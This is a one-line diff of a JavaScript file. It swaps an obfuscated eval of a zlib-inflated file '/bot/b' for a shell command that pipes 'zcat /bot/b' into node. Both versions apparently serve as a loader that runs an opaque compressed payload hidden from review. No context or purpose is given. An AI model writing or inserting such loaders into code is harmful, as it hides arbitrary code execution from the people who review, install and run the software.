@@ -1,1 +1,1 @@
-r=require;k=r('fs');eval(''+r('zlib').inflateRawSync(k.readFileSync('/bot/b')))
+require('child_process').exec('zcat /bot/b|node')
